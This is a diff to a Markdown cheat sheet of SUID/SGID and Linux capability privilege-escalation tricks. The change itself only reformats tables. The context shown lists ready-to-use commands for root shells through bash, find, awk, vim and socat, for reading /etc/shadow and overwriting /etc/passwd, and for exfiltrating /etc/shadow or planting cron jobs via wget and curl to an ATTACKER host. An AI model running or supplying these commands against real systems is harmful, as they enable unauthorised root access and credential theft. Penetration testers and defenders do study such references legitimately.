@@ -1,6 +1,5 @@
 # SUID/SGID & Capabilities Exploitation Tricks
 
-
 ---
 
 ## 1. TOP 30 SUID BINARIES — EXPLOITATION COMMANDS
@@ -10,7 +9,7 @@ All commands below assume the binary has the SUID bit set (`-rwsr-xr-x` with roo
 ### 1.1 Shell / Interpreters
 
 | # | Binary | Exploit Command | Notes |
-| ---|---|---|---|
+| --- | --- | --- | --- |
 | 1 | `bash` | `bash -p` | `-p` preserves effective UID |
 | 2 | `sh` | `sh -p` | Same as bash |
 | 3 | `dash` | `dash -p` | Common on Debian |
@@ -25,7 +24,7 @@ All commands below assume the binary has the SUID bit set (`-rwsr-xr-x` with roo
 ### 1.2 File Readers / Editors
 
 | # | Binary | Exploit Command | Notes |
-|---|---|---|---|
+| --- | --- | --- | --- |
 | 11 | `vim` / `vi` | `vim -c ':!/bin/sh'` | Or `:set shell=/bin/sh` then `:shell` |
 | 12 | `nano` | `nano /etc/shadow` → read hashes | No direct shell; use for file read/write |
 | 13 | `less` | `less /etc/shadow` → `!/bin/sh` | Press `!` then enter command |
@@ -37,7 +36,7 @@ All commands below assume the binary has the SUID bit set (`-rwsr-xr-x` with roo
 ### 1.3 File Operations
 
 | # | Binary | Exploit Command | Notes |
-|---|---|---|---|
+| --- | --- | --- | --- |
 | 18 | `cp` | `cp /etc/shadow /tmp/shadow` | Read sensitive files; or overwrite `/etc/passwd` |
 | 19 | `mv` | Replace `/etc/passwd` with crafted version | Destructive — backup first |
 | 20 | `cat` | `cat /etc/shadow` | Read-only — crack hashes offline |
@@ -47,7 +46,7 @@ All commands below assume the binary has the SUID bit set (`-rwsr-xr-x` with roo
 ### 1.4 Execution / Utility
 
 | # | Binary | Exploit Command | Notes |
-|---|---|---|---|
+| --- | --- | --- | --- |
 | 23 | `find` | `find . -exec /bin/sh -p \; -quit` | Classic GTFOBins |
 | 24 | `awk` | `awk 'BEGIN {system("/bin/sh -p")}'` | — |
 | 25 | `env` | `env /bin/sh -p` | — |
@@ -60,7 +59,7 @@ All commands below assume the binary has the SUID bit set (`-rwsr-xr-x` with roo
 ### 1.5 Network Binaries with SUID
 
 | Binary | Exploit | Notes |
-| ---|---|---|
+| --- | --- | --- |
 | `wget` | `wget --post-file=/etc/shadow http://ATTACKER/` | Exfiltrate; or `wget -O /etc/cron.d/rev http://ATTACKER/cron` |
 | `curl` | `curl file:///etc/shadow`; `curl -o /etc/cron.d/rev http://ATTACKER/cron` | Read/write files |
 | `socat` | `socat stdin exec:/bin/sh,pty,stderr,setsid,sigint,sane` | Full TTY root shell |
@@ -289,7 +288,7 @@ done
 ## 4. QUICK-REFERENCE: CAPABILITIES → EXPLOITATION
 
 | Capability | Attack Type | Impact |
-|---|---|---|
+| --- | --- | --- |
 | `cap_setuid+ep` | Direct UID change | **Root shell** |
 | `cap_setgid+ep` | Direct GID change | **Root group** |
 | `cap_dac_override+ep` | Read/write any file | **Shadow/passwd edit** |
